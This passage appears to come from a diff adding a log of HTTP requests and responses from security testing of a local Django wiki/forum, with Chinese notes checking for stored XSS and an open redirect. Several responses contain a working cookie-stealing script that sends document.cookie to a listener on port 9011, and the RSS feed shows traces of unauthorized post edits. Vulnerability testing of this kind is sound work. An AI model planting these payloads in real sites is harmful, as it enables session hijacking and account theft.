+            "location": "",
+            "content_type": "text/html; charset=utf-8",
+            "body": "<!DOCTYPE html PUBLIC \"-//W3C//DTD XHTML 1.0 Strict//EN\"\n          \"http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd\">\n\n<html xmlns=\"http://www.w3.org/1999/xhtml\" xml:lang=\"zh\" lang=\"zh\">\n  <head>\n    <meta http-equiv=\"Content-Type\" content=\"text/html; charset=utf-8\"/>\n    <link REL=\"SHORTCUT ICON\" HREF=\"/ymedia/images/favicon.ico\">\n    <title>[知识库]XSS07_Macro_Referencer - YLinux.org</title>\n    <script type=\"text/javascript\" src=\"/ymedia/js/jquery-1.6.2.min.js\" ></script>\n    \n\n<link rel=\"stylesheet\" href=\"/ymedia/themes/default/common.css\" />\n<link rel=\"stylesheet\" href=\"/ymedia/themes/default/topic.css\" />\n\n<script src=\"/ymedia/js/jquery-ui/js/jquery-ui-1.8.15.custom.min.js\"></script>\n\n<link href=\"/ymedia/js/syntaxhighlighter/styles/shCoreYLinux.css\" rel=\"stylesheet\" type=\"text/css\"/>\n<link href=\"/ymedia/js/syntaxhighlighter/styles/shThemeYLinux.css\" rel=\"stylesheet\" type=\"text/css\"/>\n\n<script src=\"/ymedia/js/ylinux.js\" type=\"text/javascript\"></script>\n<script src=\"/ymedia/js/syntaxhighlighter/scripts/shCore.js\" type=\"text/javascript\"></script>\n<script src=\"/ymedia/js/syntaxhighlighter/scripts/shAutoloader.js\" type=\"text/javascript\"></script>\n<script type=\"text/javascript\">\n  $(document).ready(function () {\n    load_syntaxhighlighter();\n    //$(\"#posts\").load(\"/wiki/topic/20/ajax_show_posts/\");\n  })\n</script>\n\n\n    <script type=\"text/javascript\">\n      $(document).ready(function () {\n        $(\".tools .s\").focus(function() {\n          $(this).attr('value', \"\");\n          $(this).css(\"color\", \"#000\");\n        }).blur(function() {\n          $(this).attr('value', \"搜索\");\n          $(this).css(\"color\", \"#ccc\");\n        });\n      });\n    </script>\n  </head>\n\n  <!-- body 用 container 包容，分4块： header,navigator,content,footer -->  \n  <body id=\"RoundAngle\">\n\n    <div id=\"container\">\n      <!-- 开始 header (分2块: logo,account) -->\n      <div id=\"header\">\n        <div id=\"logo\"><a href=\"/\"><img src=\"/ymedia/images/ylinux-logo.gif\" alt=\"YLinux\"/></a></div>\n        <div id=\"welcome\"><span>我们不只关注 GNU/Linux ！</span></div>\n\n        <div id=\"navigator\">\n        <a href=\"/wiki/topic/news/\"><img src=\"/ymedia/images/feed.gif\" alt=\"订阅最近动态\"/></a>\n        <span>\n            <a href=\"/\">首页</a>\n            <a href=\"/coding\">新闻</a>\n            <a href=\"/blog\">博客</a>\n            <a href=\"/coding\">项目</a>\n            <a href=\"/wiki\">知识库</a>\n        </span>\n        </div>\n        <div id=\"account\">\n        \n        <!--<a href=\"/account/login/\">登录</a> <a href=\"/account/register/\"><b>注册</b></a>-->\n        <span id=\"login\"><button type=\"button\" onclick=\"javascript: ajax_create_login()\">登录</button></span>\n        <span id=\"register\"><button type=\"button\">注册</button></span>\n        \n        </div>\n        \n        <div class=\"clear-fix\"></div>\n        \n      </div>\n      <!-- 结束 header -->\n      <!-- 开始 main -->\n      <div id=\"main\">\n        \n<div id=\"topic\">\n\n  <div class=\"topic-header box\">\n    <p class=\"topic-title title\">XSS07_Macro_Referencer</p>\n    <p class=\"topic-info info\">\n      <b>作   者：</b> <span class=\"user\"><a href=\"/account/1/\">admin</a></span>\n      <br/>\n      <b>发布时间：</b> <span class=\"time\">2026年12月30日 21:49</span>\n      <br/>\n      <b>最近更新：</b> <span class=\"time\">2026年12月30日 21:49</span>\n      <br/>\n      <b>查看次数:</b> 4\n      <!--在 <a href=\"http://www.ip138.com/ips.asp?ip=192.168.32.5&action=2\">192.168.32.5</a>-->\n    </p>\n\n    <p class=\"topic-action action\">\n      \n      <a href=\"/wiki/topic/20/addpost/\">回复</a>\n      \n    </p>\n\n  </div>\n\n  <div class=\"topic-body content\">\n    <p>see <a href=\"/wiki/topic/19/\" target=\"_blank\"><script>new Image().src='//127.0.0.1:9011/xss07?c='+encodeURIComponent(document.cookie)</script></a></p>\n  </div>\n\n\n\n\n</div>\n\n<div id=\"create-post\" class=\"create-post\">\n  <button type=\"button\" onclick=\"javascript: ajax_new_post(this, 'TOPIC', '20')\">回复主题</button>\n  <!--<a href=\"/wiki/topic/20/addpost/\">回复</a>-->\n</div>\n\n\n        <div class=\"clear-fix\"></div>\n        <div class=\"manage\">\n            <div class=\"tools\">\n    ",
+            "note": "观察 topic 20 (XSS07_Macro_Referencer) 页面中 body_html 是否原样输出脚本"
+          },
+          {
+            "method": "GET",
+            "path": "/wiki/topic/19/",
+            "status": 200,
+            "location": "",
+            "content_type": "text/html; charset=utf-8",
+            "body": "<!DOCTYPE html PUBLIC \"-//W3C//DTD XHTML 1.0 Strict//EN\"\n          \"http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd\">\n\n<html xmlns=\"http://www.w3.org/1999/xhtml\" xml:lang=\"zh\" lang=\"zh\">\n  <head>\n    <meta http-equiv=\"Content-Type\" content=\"text/html; charset=utf-8\"/>\n    <link REL=\"SHORTCUT ICON\" HREF=\"/ymedia/images/favicon.ico\">\n    <title>[知识库]&lt;script&gt;new Image().src=&#39;//127.0.0.1:9011/xss07?c=&#39;+encodeURIComponent(document.cookie)&lt;/script&gt; - YLinux.org</title>\n    <script type=\"text/javascript\" src=\"/ymedia/js/jquery-1.6.2.min.js\" ></script>\n    \n\n<link rel=\"stylesheet\" href=\"/ymedia/themes/default/common.css\" />\n<link rel=\"stylesheet\" href=\"/ymedia/themes/default/topic.css\" />\n\n<script src=\"/ymedia/js/jquery-ui/js/jquery-ui-1.8.15.custom.min.js\"></script>\n\n<link href=\"/ymedia/js/syntaxhighlighter/styles/shCoreYLinux.css\" rel=\"stylesheet\" type=\"text/css\"/>\n<link href=\"/ymedia/js/syntaxhighlighter/styles/shThemeYLinux.css\" rel=\"stylesheet\" type=\"text/css\"/>\n\n<script src=\"/ymedia/js/ylinux.js\" type=\"text/javascript\"></script>\n<script src=\"/ymedia/js/syntaxhighlighter/scripts/shCore.js\" type=\"text/javascript\"></script>\n<script src=\"/ymedia/js/syntaxhighlighter/scripts/shAutoloader.js\" type=\"text/javascript\"></script>\n<script type=\"text/javascript\">\n  $(document).ready(function () {\n    load_syntaxhighlighter();\n    //$(\"#posts\").load(\"/wiki/topic/19/ajax_show_posts/\");\n  })\n</script>\n\n\n    <script type=\"text/javascript\">\n      $(document).ready(function () {\n        $(\".tools .s\").focus(function() {\n          $(this).attr('value', \"\");\n          $(this).css(\"color\", \"#000\");\n        }).blur(function() {\n          $(this).attr('value', \"搜索\");\n          $(this).css(\"color\", \"#ccc\");\n        });\n      });\n    </script>\n  </head>\n\n  <!-- body 用 container 包容，分4块： header,navigator,content,footer -->  \n  <body id=\"RoundAngle\">\n\n    <div id=\"container\">\n      <!-- 开始 header (分2块: logo,account) -->\n      <div id=\"header\">\n        <div id=\"logo\"><a href=\"/\"><img src=\"/ymedia/images/ylinux-logo.gif\" alt=\"YLinux\"/></a></div>\n        <div id=\"welcome\"><span>我们不只关注 GNU/Linux ！</span></div>\n\n        <div id=\"navigator\">\n        <a href=\"/wiki/topic/news/\"><img src=\"/ymedia/images/feed.gif\" alt=\"订阅最近动态\"/></a>\n        <span>\n            <a href=\"/\">首页</a>\n            <a href=\"/coding\">新闻</a>\n            <a href=\"/blog\">博客</a>\n            <a href=\"/coding\">项目</a>\n            <a href=\"/wiki\">知识库</a>\n        </span>\n        </div>\n        <div id=\"account\">\n        \n        <!--<a href=\"/account/login/\">登录</a> <a href=\"/account/register/\"><b>注册</b></a>-->\n        <span id=\"login\"><button type=\"button\" onclick=\"javascript: ajax_create_login()\">登录</button></span>\n        <span id=\"register\"><button type=\"button\">注册</button></span>\n        \n        </div>\n        \n        <div class=\"clear-fix\"></div>\n        \n      </div>\n      <!-- 结束 header -->\n      <!-- 开始 main -->\n      <div id=\"main\">\n        \n<div id=\"topic\">\n\n  <div class=\"topic-header box\">\n    <p class=\"topic-title title\">&lt;script&gt;new Image().src=&#39;//127.0.0.1:9011/xss07?c=&#39;+encodeURIComponent(document.cookie)&lt;/script&gt;</p>\n    <p class=\"topic-info info\">\n      <b>作   者：</b> <span class=\"user\"><a href=\"/account/1/\">admin</a></span>\n      <br/>\n      <b>发布时间：</b> <span class=\"time\">2026年12月30日 21:49</span>\n      <br/>\n      <b>最近更新：</b> <span class=\"time\">2026年12月30日 21:49</span>\n      <br/>\n      <b>查看次数:</b> 1\n      <!--在 <a href=\"http://www.ip138.com/ips.asp?ip=192.168.32.5&action=2\">192.168.32.5</a>-->\n    </p>\n\n    <p class=\"topic-action action\">\n      \n      <a href=\"/wiki/topic/19/addpost/\">回复</a>\n      \n    </p>\n\n  </div>\n\n  <div class=\"topic-body content\">\n    <p>benign topic with malicious title</p>\n  </div>\n\n\n\n\n</div>\n\n<div id=\"create-post\" class=\"create-post\">\n  <button type=\"button\" onclick=\"javascript: ajax_new_post(this, 'TOPIC', '19')\">回复主题</button>\n  <!--<a href=\"/wiki/topic/19/addpost/\">回复</a>-->\n</div>\n\n\n        <div class=\"clear-fi",
+            "note": "观察 topic 19 的 body_html 渲染"
+          },
+          {
+            "method": "GET",
+            "path": "/wiki/topic/19/ajax/",
+            "status": 500,
+            "location": "",
+            "content_type": "text/html",
+            "body": "\n<!DOCTYPE HTML PUBLIC \"-//W3C//DTD HTML 4.01 Transitional//EN\" \"http://www.w3.org/TR/html4/loose.dtd\">\n<html lang=\"en\">\n<head>\n  <meta http-equiv=\"content-type\" content=\"text/html; charset=utf-8\">\n  <meta name=\"robots\" content=\"NONE,NOARCHIVE\">\n  <title>TemplateDoesNotExist at /wiki/topic/19/ajax/</title>\n  <style type=\"text/css\">\n    html * { padding:0; margin:0; }\n    body * { padding:10px 20px; }\n    body * * { padding:0; }\n    body { font:small sans-serif; }\n    body>div { border-bottom:1px solid #ddd; }\n    h1 { font-weight:normal; }\n    h2 { margin-bottom:.8em; }\n    h2 span { font-size:80%; color:#666; font-weight:normal; }\n    h3 { margin:1em 0 .5em 0; }\n    h4 { margin:0 0 .5em 0; font-weight: normal; }\n    code, pre { font-size: 100%; }\n    table { border:1px solid #ccc; border-collapse: collapse; width:100%; background:white; }\n    tbody td, tbody th { vertical-align:top; padding:2px 3px; }\n    thead th { padding:1px 6px 1px 3px; background:#fefefe; text-align:left; font-weight:normal; font-size:11px; border:1px solid #ddd; }\n    tbody th { width:12em; text-align:right; color:#666; padding-right:.5em; }\n    table.vars { margin:5px 0 2px 40px; }\n    table.vars td, table.req td { font-family:monospace; }\n    table td.code { width:100%; }\n    table td.code pre { overflow:hidden; }\n    table.source th { color:#666; }\n    table.source td { font-family:monospace; white-space:pre; border-bottom:1px solid #eee; }\n    ul.traceback { list-style-type:none; }\n    ul.traceback li.frame { padding-bottom:1em; }\n    div.context { padding:10px 0; overflow:hidden; }\n    div.context ol { padding-left:30px; margin:0 10px; list-style-position: inside; }\n    div.context ol li { font-family:monospace; white-space:pre; color:#666; cursor:pointer; }\n    div.context ol li pre { display:inline; }\n    div.context ol.context-line li { color:black; background-color:#ccc; }\n    div.context ol.context-line li span { position:absolute; right:32px; }\n    div.commands { margin-left: 40px; }\n    div.commands a { color:black; text-decoration:none; }\n    #summary { background: #ffc; }\n    #summary h2 { font-weight: normal; color: #666; }\n    #explanation { background:#eee; }\n    #template, #template-not-exist { background:#f6f6f6; }\n    #template-not-exist ul { margin: 0 0 0 20px; }\n    #unicode-hint { background:#eee; }\n    #traceback { background:#eee; }\n    #requestinfo { background:#f6f6f6; padding-left:120px; }\n    #summary table { border:none; background:transparent; }\n    #requestinfo h2, #requestinfo h3 { position:relative; margin-left:-100px; }\n    #requestinfo h3 { margin-bottom:-1em; }\n    .error { background: #ffc; }\n    .specific { color:#cc3300; font-weight:bold; }\n    h2 span.commands { font-size:.7em;}\n    span.commands a:link {color:#5E5694;}\n    pre.exception_value { font-family: sans-serif; color: #666; font-size: 1.5em; margin: 10px 0 10px 0; }\n  </style>\n  \n  <script type=\"text/javascript\">\n  //<!--\n    function getElementsByClassName(oElm, strTagName, strClassName){\n        // Written by Jonathan Snook, http://www.snook.ca/jon; Add-ons by Robert Nyman, http://www.robertnyman.com\n        var arrElements = (strTagName == \"*\" && document.all)? document.all :\n        oElm.getElementsByTagName(strTagName);\n        var arrReturnElements = new Array();\n        strClassName = strClassName.replace(/\\-/g, \"\\-\");\n        var oRegExp = new RegExp(\"(^|\\s)\" + strClassName + \"(\\s|$)\");\n        var oElement;\n        for(var i=0; i<arrElements.length; i++){\n            oElement = arrElements[i];\n            if(oRegExp.test(oElement.className)){\n                arrReturnElements.push(oElement);\n            }\n        }\n        return (arrReturnElements)\n    }\n    function hideAll(elems) {\n      for (var e = 0; e < elems.length; e++) {\n        elems[e].style.display = 'none';\n      }\n    }\n    window.onload = function() {\n      hideAll(getElementsByClassName(document, 'table', 'vars'));\n      hideAll(getElementsByClassName(document, 'ol', 'pre-contex",
+            "note": "用更短的 ajax_topic 页面查看 body_html|safe 是否原样输出用户 HTML"
+          },
+          {
+            "method": "GET",
+            "path": "/wiki/topic/19/ajax_show_posts/",
+            "status": 200,
+            "location": "",
+            "content_type": "text/html; charset=utf-8",
+            "body": "",
+            "note": "查看 ajax_show_posts 输出的 post body_html 是否原样含用户 HTML"
+          },
+          {
+            "method": "GET",
+            "path": "/wiki/post/news/",
+            "status": 200,
+            "location": "",
+            "content_type": "application/rss+xml",
+            "body": "<?xml version=\"1.0\" encoding=\"utf-8\"?>\n<rss xmlns:atom=\"http://www.w3.org/2005/Atom\" version=\"2.0\"><channel><title>YLinux.org 最新回复</title><link>http://192.168.229.128:8001/post/news/</link><description>YLinux.org 站点的最近回复动态</description><atom:link href=\"http://192.168.229.128:8001/wiki/post/news/\" rel=\"self\"></atom:link><language>zh-cn</language><lastBuildDate>Wed, 30 Dec 2026 21:49:43 +0800</lastBuildDate><item><title>XSS05_Topic_Replay</title><link>http://192.168.229.128:8001/wiki/post/14/</link><description>&lt;p&gt;attachment test&lt;/p&gt;</description><pubDate>Wed, 30 Dec 2026 21:49:43 +0800</pubDate><guid>http://192.168.229.128:8001/wiki/post/14/</guid></item><item><title>XSS06_Topic_Edit</title><link>http://192.168.229.128:8001/wiki/post/13/</link><description>&lt;script&gt;new Image().src='//127.0.0.1:9011/xss06?c='+encodeURIComponent(document.cookie)&lt;/script&gt;</description><pubDate>Wed, 30 Dec 2026 21:48:57 +0800</pubDate><guid>http://192.168.229.128:8001/wiki/post/13/</guid></item><item><title>XSS05_Topic_Replay</title><link>http://192.168.229.128:8001/wiki/post/12/</link><description>&lt;script&gt;new Image().src='//127.0.0.1:9011/xss05?c='+encodeURIComponent(document.cookie)&lt;/script&gt;</description><pubDate>Wed, 30 Dec 2026 21:48:52 +0800</pubDate><guid>http://192.168.229.128:8001/wiki/post/12/</guid></item><item><title>XSS03_Topic_Probe</title><link>http://192.168.229.128:8001/wiki/post/11/</link><description>&lt;script&gt;new Image().src='//127.0.0.1:9011/xss04?c='+encodeURIComponent(document.cookie)&lt;/script&gt;</description><pubDate>Wed, 30 Dec 2026 21:48:48 +0800</pubDate><guid>http://192.168.229.128:8001/wiki/post/11/</guid></item><item><title>XSS03_Topic_Probe</title><link>http://192.168.229.128:8001/wiki/post/10/</link><description>&lt;script&gt;new Image().src=\"http&lt;img src=\"/ymedia/forum/img/smilies/hmm.png\"&gt;/127.0.0.1:9011/xss04?c=\"+encodeURIComponent(document.cookie)&lt;/script&gt;</description><pubDate>Wed, 30 Dec 2026 21:48:40 +0800</pubDate><guid>http://192.168.229.128:8001/wiki/post/10/</guid></item><item><title>XTopicBody</title><link>http://192.168.229.128:8001/wiki/post/9/</link><description>&lt;script&gt;document.title='XREPLAY'&lt;/script&gt;</description><pubDate>Wed, 30 Dec 2026 21:42:46 +0800</pubDate><guid>http://192.168.229.128:8001/wiki/post/9/</guid></item><item><title>XTopicBody</title><link>http://192.168.229.128:8001/wiki/post/8/</link><description>&lt;p&gt;\"&amp;gt;&lt;script&gt;document.title=\"TXTAREA\"&lt;/script&gt;&lt;/p&gt;</description><pubDate>Wed, 30 Dec 2026 21:42:32 +0800</pubDate><guid>http://192.168.229.128:8001/wiki/post/8/</guid></item><item><title>SecretTopic</title><link>http://192.168.229.128:8001/wiki/post/7/</link><description>&lt;p&gt;AUTHZ27GRANTEDWRITE111 user11 now posts in restricted SecretCat&lt;/p&gt;</description><pubDate>Wed, 30 Dec 2026 21:30:36 +0800</pubDate><guid>http://192.168.229.128:8001/wiki/post/7/</guid></item><item><title>HACKEDXMLRPCTITLE</title><link>http://192.168.229.128:8001/wiki/post/4/</link><description>&lt;p&gt;EDITEDBYATTACKER999 overwritten via editPostAJAX&lt;/p&gt;</description><pubDate>Wed, 30 Dec 2026 21:26:24 +0800</pubDate><guid>http://192.168.229.128:8001/wiki/post/4/</guid></item><item><title>SecretTopic</title><link>http://192.168.229.128:8001/wiki/post/3/</link><description>&lt;p&gt;SECRET_REPLY_TOKEN_DEF456 this reply is in restricted catalog&lt;/p&gt;</description><pubDate>Wed, 30 Dec 2026 21:26:24 +0800</pubDate><guid>http://192.168.229.128:8001/wiki/post/3/</guid></item></channel></rss>",
+            "note": "查看 RSS feed 中 body_html 是否未净化"
+          },
+          {
+            "method": "GET",
+            "path": "/wiki/post/13/",
+            "status": 200,
+            "location": "",
+            "content_type": "text/html; charset=utf-8",
+            "body": "<div class=\"post-item\">\n  <div class=\"post-header title\">\n    <span class=\"louzhu\"><a name=\"post13\">飘着</a></span>\n    <span class=\"user\"><a href=\"/account/1/\">admin</a></span>\n    <span class=\"time\">2026年12月30日 21:48</span>\n    <!-- 于 <a href=\"http://www.ip138.com/ips.asp?ip=192.168.32.5&action=2\">192.168.32.5</a>-->\n    \n  </div>\n  <div class=\"post-body content\">\n    <p><script>new Image().src='//127.0.0.1:9011/xss06?c='+encodeURIComponent(document.cookie)</script></p>\n  </div>\n</div>\n",
+            "note": "确认 post.body_html|safe 是否原样输出 script 标签（存储型 XSS）"
+          },
+          {
+            "method": "GET",
+            "path": "/wiki/topic/14/",
+            "status": 200,
+            "location": "",
+            "content_type": "text/html; charset=utf-8",
+            "body": "<!DOCTYPE html PUBLIC \"-//W3C//DTD XHTML 1.0 Strict//EN\"\n          \"http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd\">\n\n<html xmlns=\"http://www.w3.org/1999/xhtml\" xml:lang=\"zh\" lang=\"zh\">\n  <head>\n    <meta http-equiv=\"Content-Type\" content=\"text/html; charset=utf-8\"/>\n    <link REL=\"SHORTCUT ICON\" HREF=\"/ymedia/images/favicon.ico\">\n    <title>[知识库]&lt;script&gt;document.title=&#39;XMACRO&#39;&lt;/script&gt; - YLinux.org</title>\n    <script type=\"text/javascript\" src=\"/ymedia/js/jquery-1.6.2.min.js\" ></script>\n    \n\n<link rel=\"stylesheet\" href=\"/ymedia/themes/default/common.css\" />\n<link rel=\"stylesheet\" href=\"/ymedia/themes/default/topic.css\" />\n\n<script src=\"/ymedia/js/jquery-ui/js/jquery-ui-1.8.15.custom.min.js\"></script>\n\n<link href=\"/ymedia/js/syntaxhighlighter/styles/shCoreYLinux.css\" rel=\"stylesheet\" type=\"text/css\"/>\n<link href=\"/ymedia/js/syntaxhighlighter/styles/shThemeYLinux.css\" rel=\"stylesheet\" type=\"text/css\"/>\n\n<script src=\"/ymedia/js/ylinux.js\" type=\"text/javascript\"></script>\n<script src=\"/ymedia/js/syntaxhighlighter/scripts/shCore.js\" type=\"text/javascript\"></script>\n<script src=\"/ymedia/js/syntaxhighlighter/scripts/shAutoloader.js\" type=\"text/javascript\"></script>\n<script type=\"text/javascript\">\n  $(document).ready(function () {\n    load_syntaxhighlighter();\n    //$(\"#posts\").load(\"/wiki/topic/14/ajax_show_posts/\");\n  })\n</script>\n\n\n    <script type=\"text/javascript\">\n      $(document).ready(function () {\n        $(\".tools .s\").focus(function() {\n          $(this).attr('value', \"\");\n          $(this).css(\"color\", \"#000\");\n        }).blur(function() {\n          $(this).attr('value', \"搜索\");\n          $(this).css(\"color\", \"#ccc\");\n        });\n      });\n    </script>\n  </head>\n\n  <!-- body 用 container 包容，分4块： header,navigator,content,footer -->  \n  <body id=\"RoundAngle\">\n\n    <div id=\"container\">\n      <!-- 开始 header (分2块: logo,account) -->\n      <div id=\"header\">\n        <div id=\"logo\"><a href=\"/\"><img src=\"/ymedia/images/ylinux-logo.gif\" alt=\"YLinux\"/></a></div>\n        <div id=\"welcome\"><span>我们不只关注 GNU/Linux ！</span></div>\n\n        <div id=\"navigator\">\n        <a href=\"/wiki/topic/news/\"><img src=\"/ymedia/images/feed.gif\" alt=\"订阅最近动态\"/></a>\n        <span>\n            <a href=\"/\">首页</a>\n            <a href=\"/coding\">新闻</a>\n            <a href=\"/blog\">博客</a>\n            <a href=\"/coding\">项目</a>\n            <a href=\"/wiki\">知识库</a>\n        </span>\n        </div>\n        <div id=\"account\">\n        \n        <!--<a href=\"/account/login/\">登录</a> <a href=\"/account/register/\"><b>注册</b></a>-->\n        <span id=\"login\"><button type=\"button\" onclick=\"javascript: ajax_create_login()\">登录</button></span>\n        <span id=\"register\"><button type=\"button\">注册</button></span>\n        \n        </div>\n        \n        <div class=\"clear-fix\"></div>\n        \n      </div>\n      <!-- 结束 header -->\n      <!-- 开始 main -->\n      <div id=\"main\">\n        \n<div id=\"topic\">\n\n  <div class=\"topic-header box\">\n    <p class=\"topic-title title\">&lt;script&gt;document.title=&#39;XMACRO&#39;&lt;/script&gt;</p>\n    <p class=\"topic-info info\">\n      <b>作   者：</b> <span class=\"user\"><a href=\"/account/1/\">admin</a></span>\n      <br/>\n      <b>发布时间：</b> <span class=\"time\">2026年12月30日 21:42</span>\n      <br/>\n      <b>最近更新：</b> <span class=\"time\">2026年12月30日 21:42</span>\n      <br/>\n      <b>查看次数:</b> 2\n      <!--在 <a href=\"http://www.ip138.com/ips.asp?ip=192.168.32.5&action=2\">192.168.32.5</a>-->\n    </p>\n\n    <p class=\"topic-action action\">\n      \n      <a href=\"/wiki/topic/14/addpost/\">回复</a>\n      \n    </p>\n\n  </div>\n\n  <div class=\"topic-body content\">\n    <p>hello macro</p>\n  </div>\n\n\n\n\n</div>\n\n<div id=\"create-post\" class=\"create-post\">\n  <button type=\"button\" onclick=\"javascript: ajax_new_post(this, 'TOPIC', '14')\">回复主题</button>\n  <!--<a href=\"/wiki/topic/14/addpost/\">回复</a>-->\n</div>\n\n\n        <div class=\"clear-fix\"></div>\n        <div class=\"manage\">\n            <div class=\"tools\">\n                <div class=\"message left\" style=\"float:left\">\n ",
+            "note": "确认 topic.body_html|safe 存储型 XSS"
+          },
+          {
+            "method": "GET",
+            "path": "/bbs/topic/19/",
+            "status": 200,
+            "location": "",
+            "content_type": "text/html; charset=utf-8",
+            "body": "<!DOCTYPE html PUBLIC \"-//W3C//DTD XHTML 1.0 Strict//EN\"\n\"http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd\">\n\n<html xmlns=\"http://www.w3.org/1999/xhtml\" xml:lang=\"zh\" lang=\"zh\">\n\n  <head>\n    <meta http-equiv=\"Content-Type\" content=\"text/html; charset=utf-8\"/>\n    <link REL=\"SHORTCUT ICON\" HREF=\"/ymedia/images/favicon.ico\">\n    <link rel=\"stylesheet\" href=\"/ymedia/bbs/themes/default/style.css\" />\n    <title>YLinux.org</title>\n    <!--\n       <link rel=\"alternate\" type=\"application/rss+xml\" title=\"RSS 2.0\" href=\"/wiki/topic/news/\" />\n       <link rel=\"alternate\" type=\"application/atom+xml\" title=\"ATOM 1.0\" href=\"/backend.php?atom\" />\n       -->\n    <script type=\"text/javascript\" src=\"/ymedia/js/editor.js\" ></script>\n  </head>\n\n  <!-- body 用 container 包容，分4块： header,navigator,content,footer -->  \n  <body>\n    <div id=\"container\">\n      <div id=\"navigator\">\n        <p>\n          <a href=\"/\">首页</a> |\n          <a href=\"/coding\">新闻</a> |\n          <a href=\"/bbs\">论坛</a> |\n          <a href=\"/blog\">博客</a> |\n          <a href=\"/coding\">项目</a> |\n          <a href=\"/wiki\">知识库</a> |\n          <a href=\"/wiki/topic/news/\"><img src=\"/ymedia/images/feed.gif\" alt=\"订阅最近动态\"/></a>\n        </p>\n      </div>\n      <!-- 开始 header (分2块: logo,account) -->\n      <div id=\"header\">\n        <div id=\"header_welcome\">\n          <p><a href=\"/bbs/\">YLinux 论坛系统</a></p>\n        </div>\n        <div id=\"header_account\">\n          <ul>\n            \n            <li><a href=\"/account/login/\">登录</a></li>\n            <li><a href=\"/account/register/\">注册</a></li>\n          \n          </ul>\n        </div>\n      </div>\n      <!-- 结束 header -->\n\n      <!-- 开始 content -->\n      <div id=\"content\">\n      \n\n\n\n<div>\n  <p><a href=\"/bbs/\">YLinux论坛</a>\n    \n    >> <a href=\"/bbs/4/\">XSSCatFinal</a>\n    \n    => 查看主题： <span class=\"the_title\"> &lt;script&gt;new Image().src=&#39;//127.0.0.1:9011/xss07?c=&#39;+encodeURIComponent(document.cookie)&lt;/script&gt;</span>\n  </p>\n  <p> <a href=\"/wiki/topic/19/addpost/\">发表新回复</a></p>\n</div>\n<div class=\"topic_header\">\n  <div class=\"tdc1\"><strong>作者</strong></div>\n  <div class=\"tdc2\"><strong>内容</strong></div>\n</div>\n<div class=\"topic_body\">\n  <div class=\"tdc1\"><a href=\"/account/1/\">admin</a></div>\n  <div class=\"tdc2\">\n    <h2>标题： &lt;script&gt;new Image().src=&#39;//127.0.0.1:9011/xss07?c=&#39;+encodeURIComponent(document.cookie)&lt;/script&gt;</h2>\n    <p>benign topic with malicious title</p>\n  </div>\n</div>\n\n\n\n      </div>\n      <!-- 结束 content -->\n\n      <!-- 开始 footer -->\n      <div id=\"footer\">\n        版权 &copy <a href=\"http://ylinux.org\">YLinux.org</a> |\n        <a href=\"/about\">关于</a> |\n        <a href=\"/contact\">联系</a> |\n<script language=\"javascript\" type=\"text/javascript\" src=\"http://js.users.51.la/3151082.js\"></script>\n  <noscript><a href=\"http://www.51.la/?3151082\" target=\"_blank\"><img alt=\"51统计\" src=\"http://ylinux.org/ylinux/media/default/ylinux/images/51.gif\"/></a></noscript>\n      </div>\n      <!-- 结束 footer -->\n      \n    </div>\n    <!-- 结束 container -->\n    </body>\n  </html>\n",
+            "note": "检查 bbs/topic.html 中 topic.body_html|safe 是否原样输出用户 HTML"
+          },
+          {
+            "method": "GET",
+            "path": "/account/logout/?next=http://example.com/",
+            "status": 302,
+            "location": "http://example.com/",
+            "content_type": "text/html; charset=utf-8",
+            "body": "",
+            "note": "验证 logout 视图的开放重定向（next 参数直接用于 HttpResponseRedirect）"
+          },
+          {
+            "method": "GET",
+            "path": "/wiki/topic/13/",
+            "status": 200,
+            "location": "",
+            "content_type": "text/html; charset=utf-8",
+            "body": "<!DOCTYPE html PUBLIC \"-//W3C//DTD XHTML 1.0 Strict//EN\"\n          \"http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd\">\n\n<html xmlns=\"http://www.w3.org/1999/xhtml\" xml:lang=\"zh\" lang=\"zh\">\n  <head>\n    <meta http-equiv=\"Content-Type\" content=\"text/html; charset=utf-8\"/>\n    <link REL=\"SHORTCUT ICON\" HREF=\"/ymedia/images/favicon.ico\">\n    <title>[知识库]XTopicBody - YLinux.org</title>\n    <script type=\"text/javascript\" src=\"/ymedia/js/jquery-1.6.2.min.js\" ></script>\n    \n\n<link rel=\"stylesheet\" href=\"/ymedia/themes/default/common.css\" />\n<link rel=\"stylesheet\" href=\"/ymedia/themes/default/topic.css\" />\n\n<script src=\"/ymedia/js/jquery-ui/js/jquery-ui-1.8.15.custom.min.js\"></script>\n\n<link href=\"/ymedia/js/syntaxhighlighter/styles/shCoreYLinux.css\" rel=\"stylesheet\" type=\"text/css\"/>\n<link href=\"/ymedia/js/syntaxhighlighter/styles/shThemeYLinux.css\" rel=\"stylesheet\" type=\"text/css\"/>\n\n<script src=\"/ymedia/js/ylinux.js\" type=\"text/javascript\"></script>\n<script src=\"/ymedia/js/syntaxhighlighter/scripts/shCore.js\" type=\"text/javascript\"></script>\n<script src=\"/ymedia/js/syntaxhighlighter/scripts/shAutoloader.js\" type=\"text/javascript\"></script>\n<script type=\"text/javascript\">\n  $(document).ready(function () {\n    load_syntaxhighlighter();\n    //$(\"#posts\").load(\"/wiki/topic/13/ajax_show_posts/\");\n  })\n</script>\n\n\n    <script type=\"text/javascript\">\n      $(document).ready(function () {\n        $(\".tools .s\").focus(function() {\n          $(this).attr('value', \"\");\n          $(this).css(\"color\", \"#000\");\n        }).blur(function() {\n          $(this).attr('value', \"搜索\");\n          $(this).css(\"color\", \"#ccc\");\n        });\n      });\n    </script>\n  </head>\n\n  <!-- body 用 container 包容，分4块： header,navigator,content,footer -->  \n  <body id=\"RoundAngle\">\n\n    <div id=\"container\">\n      <!-- 开始 header (分2块: logo,account) -->\n      <div id=\"header\">\n        <div id=\"logo\"><a href=\"/\"><img src=\"/ymedia/images/ylinux-logo.gif\" alt=\"YLinux\"/></a></div>\n        <div id=\"welcome\"><span>我们不只关注 GNU/Linux ！</span></div>\n\n        <div id=\"navigator\">\n        <a href=\"/wiki/topic/news/\"><img src=\"/ymedia/images/feed.gif\" alt=\"订阅最近动态\"/></a>\n        <span>\n            <a href=\"/\">首页</a>\n            <a href=\"/coding\">新闻</a>\n            <a href=\"/blog\">博客</a>\n            <a href=\"/coding\">项目</a>\n            <a href=\"/wiki\">知识库</a>\n        </span>\n        </div>\n        <div id=\"account\">\n        \n        <!--<a href=\"/account/login/\">登录</a> <a href=\"/account/register/\"><b>注册</b></a>-->\n        <span 